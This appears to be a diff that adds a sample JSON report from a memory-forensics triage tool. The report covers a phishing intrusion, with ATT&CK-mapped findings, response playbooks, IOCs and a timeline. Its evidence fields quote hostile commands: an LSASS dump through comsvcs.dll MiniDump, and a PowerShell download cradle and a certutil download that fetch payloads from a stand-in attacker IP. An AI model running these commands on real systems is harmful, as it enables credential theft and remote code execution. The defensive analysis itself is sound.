@@ -1,0 +1,469 @@
+{
+  "case": "case-phish-c2",
+  "generated": "2026-12-19 11:47 UTC",
+  "tool": "memtriage 0.1.0",
+  "risk_score": 295,
+  "risk_level": "CRITICAL",
+  "counts": {
+    "critical": 3,
+    "high": 6,
+    "medium": 2,
+    "low": 1
+  },
+  "processes_analysed": 18,
+  "findings": [
+    {
+      "rule": "credential_dumping",
+      "title": "LSASS credential dumping command",
+      "severity": "critical",
+      "pid": 4512,
+      "process": "rundll32.exe",
+      "techniques": [
+        "T1003.001"
+      ],
+      "evidence": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 C:\\Users\\Public\\l.dmp full",
+      "iocs": [],
+      "score": 40
+    },
+    {
+      "rule": "injected_code",
+      "title": "Injected executable memory",
+      "severity": "critical",
+      "pid": 4700,
+      "process": "rundll32.exe",
+      "techniques": [
+        "T1055"
+      ],
+      "evidence": "PAGE_EXECUTE_READWRITE private region at 0x2a40000 starts with an MZ header (a full PE file mapped into memory)",
+      "iocs": [],
+      "score": 40
+    },
+    {
+      "rule": "hidden_process",
+      "title": "Process hidden from the active process list (possible DKOM rootkit)",
+      "severity": "critical",
+      "pid": 4800,
+      "process": "update.exe",
+      "techniques": [
+        "T1014"
+      ],
+      "evidence": "update.exe (PID 4800) found by psscan but not by pslist and has no exit time",
+      "iocs": [],
+      "score": 40
+    },
+    {
+      "rule": "office_spawns_shell",
+      "title": "winword.exe spawned powershell.exe",
+      "severity": "high",
+      "pid": 4388,
+      "process": "powershell.exe",
+      "techniques": [
+        "T1204.002",
+        "T1059"
+      ],
+      "evidence": "winword.exe (PID 4120) -> powershell.exe (PID 4388); document or browser launching a shell is a common phishing execution chain",
+      "iocs": [],
+      "score": 25
+    },
+    {
+      "rule": "powershell_abuse",
+      "title": "Suspicious PowerShell command line",
+      "severity": "high",
+      "pid": 4388,
+      "process": "powershell.exe",
+      "techniques": [
+        "T1059.001",
+        "T1027",
+        "T1105"
+      ],
+      "evidence": "Indicators: encoded command, hidden window, Invoke-Expression, download cradle, no profile\nDecoded payload: IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.45/stage2.ps1')",
+      "iocs": [
+        "203.0.113.45",
+        "http://203.0.113.45/stage2.ps1"
+      ],
+      "score": 25
+    },
+    {
+      "rule": "suspicious_network",
+      "title": "Suspicious outbound connection",
+      "severity": "high",
+      "pid": 4388,
+      "process": "powershell.exe",
+      "techniques": [
+        "T1071"
+      ],
+      "evidence": "TCPv4 10.0.5.23:49802 -> 203.0.113.45:80 (CLOSED); powershell.exe should not normally talk to the internet",
+      "iocs": [
+        "203.0.113.45:80"
+      ],
+      "score": 25
+    },
+    {
+      "rule": "lolbin",
+      "title": "Living-off-the-land binary abuse: certutil download",
+      "severity": "high",
+      "pid": 4560,
+      "process": "certutil.exe",
+      "techniques": [
+        "T1105"
+      ],
+      "evidence": "certutil.exe -urlcache -split -f http://203.0.113.45/msupd.dll C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll",
+      "iocs": [
+        "http://203.0.113.45/msupd.dll"
+      ],
+      "score": 25
+    },
+    {
+      "rule": "masquerading",
+      "title": "System process name used by a suspicious process: svchost.exe",
+      "severity": "high",
+      "pid": 4620,
+      "process": "svchost.exe",
+      "techniques": [
+        "T1036.005"
+      ],
+      "evidence": "unexpected parent powershell.exe; unexpected path C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe",
+      "iocs": [
+        "C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe"
+      ],
+      "score": 25
+    },
+    {
+      "rule": "suspicious_network",
+      "title": "Suspicious outbound connection",
+      "severity": "high",
+      "pid": 4700,
+      "process": "rundll32.exe",
+      "techniques": [
+        "T1071"
+      ],
+      "evidence": "TCPv4 10.0.5.23:49815 -> 203.0.113.45:4444 (ESTABLISHED); rundll32.exe should not normally talk to the internet; remote port 4444 is common for C2 frameworks",
+      "iocs": [
+        "203.0.113.45:4444"
+      ],
+      "score": 25
+    },
+    {
+      "rule": "user_writable_exec",
+      "title": "Executable running from a user-writable folder",
+      "severity": "medium",
+      "pid": 4620,
+      "process": "svchost.exe",
+      "techniques": [
+        "T1204.002"
+      ],
+      "evidence": "C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe",
+      "iocs": [
+        "C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe"
+      ],
+      "score": 10
+    },
+    {
+      "rule": "user_writable_dll",
+      "title": "DLL loaded from a user-writable folder",
+      "severity": "medium",
+      "pid": 4700,
+      "process": "rundll32.exe",
+      "techniques": [
+        "T1574.002"
+      ],
+      "evidence": "C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll",
+      "iocs": [
+        "C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll"
+      ],
+      "score": 10
+    },
+    {
+      "rule": "injected_code",
+      "title": "Injected executable memory",
+      "severity": "low",
+      "pid": 3020,
+      "process": "chrome.exe",
+      "techniques": [
+        "T1055"
+      ],
+      "evidence": "PAGE_EXECUTE_READWRITE private region at 0x1f00000; likely JIT-compiled code, review only if other findings involve this process",
+      "iocs": [],
+      "score": 5
+    }
+  ],
+  "techniques": [
+    {
+      "id": "T1003.001",
+      "name": "OS Credential Dumping: LSASS Memory",
+      "tactic": "Credential Access",
+      "playbook": [
+        "Assume every credential cached on the host is compromised; reset privileged and service accounts that logged on",
+        "Hunt for lateral movement from this host using the dumped accounts",
+        "Enable LSASS protection (RunAsPPL / Credential Guard) as a hardening action"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1003/001/"
+    },
+    {
+      "id": "T1014",
+      "name": "Rootkit",
+      "tactic": "Defense Evasion",
+      "playbook": [
+        "Treat the host as fully compromised; do not trust live-response tools on it",
+        "Compare pslist and psscan results and dump the hidden process for analysis",
+        "Plan for reimaging rather than cleaning"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1014/"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "tactic": "Defense Evasion",
+      "playbook": [
+        "Decode or deobfuscate the content and record the clear-text payload in the case notes"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1027/"
+    },
+    {
+      "id": "T1036.005",
+      "name": "Masquerading: Match Legitimate Name or Location",
+      "tactic": "Defense Evasion",
+      "playbook": [
+        "Verify the binary path and signature of the process that uses a system name",
+        "Hash the file and check it against threat intelligence"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1036/005/"
+    },
+    {
+      "id": "T1055",
+      "name": "Process Injection",
+      "tactic": "Defense Evasion / Privilege Escalation",
+      "playbook": [
+        "Isolate the host from the network (EDR containment) before rebooting, to keep volatile evidence",
+        "Dump the injected memory regions (vol windows.malfind --dump) and hash them for threat intel lookups",
+        "Identify the injecting process and its parent to find the initial execution point"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1055/"
+    },
+    {
+      "id": "T1059",
+      "name": "Command and Scripting Interpreter",
+      "tactic": "Execution",
+      "playbook": [
+        "Review the full command line and the parent process that launched it",
+        "Check whether the same interpreter chain appears on other hosts"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1059/"
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "tactic": "Execution",
+      "playbook": [
+        "Decode the PowerShell command line and extract URLs, IPs and dropped file paths as IOCs",
+        "Pull PowerShell Script Block (4104) and Module (4103) logs for the same time window",
+        "Search the fleet for the same command line or parent process pattern"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1059/001/"
+    },
+    {
+      "id": "T1071",
+      "name": "Application Layer Protocol (C2)",
+      "tactic": "Command and Control",
+      "playbook": [
+        "Block the remote IP and port at the firewall and search network logs for other internal hosts talking to it",
+        "Capture traffic to the remote endpoint if the host is still online, then contain the host"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1071/"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "tactic": "Command and Control",
+      "playbook": [
+        "Block the download URL and domain at the proxy and DNS layer",
+        "Recover the downloaded file from disk or memory and hash it"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1105/"
+    },
+    {
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File",
+      "tactic": "Execution",
+      "playbook": [
+        "Identify the document or file the user opened and quarantine it from mail and file shares",
+        "Find other recipients of the same phishing email and purge it from their mailboxes",
+        "Reset the affected user's credentials and review recent sign-ins"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1204/002/"
+    },
+    {
+      "id": "T1574.002",
+      "name": "Hijack Execution Flow: DLL Side-Loading",
+      "tactic": "Persistence / Defense Evasion",
+      "playbook": [
+        "Collect the DLL from the user-writable path and hash it",
+        "Check what legitimate program loads it and how it got there"
+      ],
+      "url": "https://attack.mitre.org/techniques/T1574/002/"
+    }
+  ],
+  "iocs": [
+    "203.0.113.45",
+    "203.0.113.45:4444",
+    "203.0.113.45:80",
+    "C:\\Users\\jdoe\\AppData\\Local\\Temp\\msupd.dll",
+    "C:\\Users\\jdoe\\AppData\\Roaming\\svchost.exe",
+    "http://203.0.113.45/msupd.dll",
+    "http://203.0.113.45/stage2.ps1"
+  ],
+  "process_tree": [
+    "System (4)",
+    "    smss.exe (340)",
+    "        csrss.exe (432)",
+    "        wininit.exe (508)",
+    "            services.exe (640)",
+    "                svchost.exe (780)",
+    "                svchost.exe (912)",
+    "            lsass.exe (652)",
+    "        winlogon.exe (560)",
+    "explorer.exe (2140)",
+    "    chrome.exe (3020)  <-- LOW",
+    "    OUTLOOK.EXE (3300)",
+    "        WINWORD.EXE (4120)",
+    "            powershell.exe (4388)  <-- HIGH",
+    "                rundll32.exe (4512)  <-- CRITICAL",
+    "                certutil.exe (4560)  <-- HIGH",
+    "                svchost.exe (4620)  <-- HIGH",
+    "                rundll32.exe (4700)  <-- CRITICAL"
+  ],
+  "timeline": [
+    {
+      "time": "2026-11-03T14:00:00+00:00",
+      "event": "process start",
+      "detail": "System (4)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:01+00:00",
+      "event": "process start",
+      "detail": "smss.exe (340)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:02+00:00",
+      "event": "process start",
+      "detail": "csrss.exe (432)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:02+00:00",
+      "event": "process start",
+      "detail": "wininit.exe (508)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:02+00:00",
+      "event": "process start",
+      "detail": "winlogon.exe (560)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:03+00:00",
+      "event": "process start",
+      "detail": "services.exe (640)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:03+00:00",
+      "event": "process start",
+      "detail": "lsass.exe (652)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:04+00:00",
+      "event": "process start",
+      "detail": "svchost.exe (780)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:04+00:00",
+      "event": "process start",
+      "detail": "svchost.exe (912)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:00:05+00:00",
+      "event": "network connection",
+      "detail": "svchost.exe (912) -> 0.0.0.0:0",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:01:10+00:00",
+      "event": "process start",
+      "detail": "explorer.exe (2140)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:02:00+00:00",
+      "event": "process start",
+      "detail": "chrome.exe (3020)",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:02:05+00:00",
+      "event": "network connection",
+      "detail": "chrome.exe (3020) -> 198.51.100.20:443",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:02:30+00:00",
+      "event": "process start",
+      "detail": "OUTLOOK.EXE (3300)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:09:12+00:00",
+      "event": "process start",
+      "detail": "WINWORD.EXE (4120)",
+      "flagged": false
+    },
+    {
+      "time": "2026-11-03T14:09:15+00:00",
+      "event": "process start",
+      "detail": "powershell.exe (4388)",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:09:16+00:00",
+      "event": "network connection",
+      "detail": "powershell.exe (4388) -> 203.0.113.45:80",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:09:18+00:00",
+      "event": "process start",
+      "detail": "certutil.exe (4560)",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:09:21+00:00",
+      "event": "process start",
+      "detail": "rundll32.exe (4700)",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:09:25+00:00",
+      "event": "network connection",
+      "detail": "rundll32.exe (4700) -> 203.0.113.45:4444",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:11:02+00:00",
+      "event": "process start",
+      "detail": "rundll32.exe (4512)",
+      "flagged": true
+    },
+    {
+      "time": "2026-11-03T14:12:40+00:00",
+      "event": "process start",
+      "detail": "svchost.exe (4620)",
+      "flagged": true
+    }
+  ]
+}
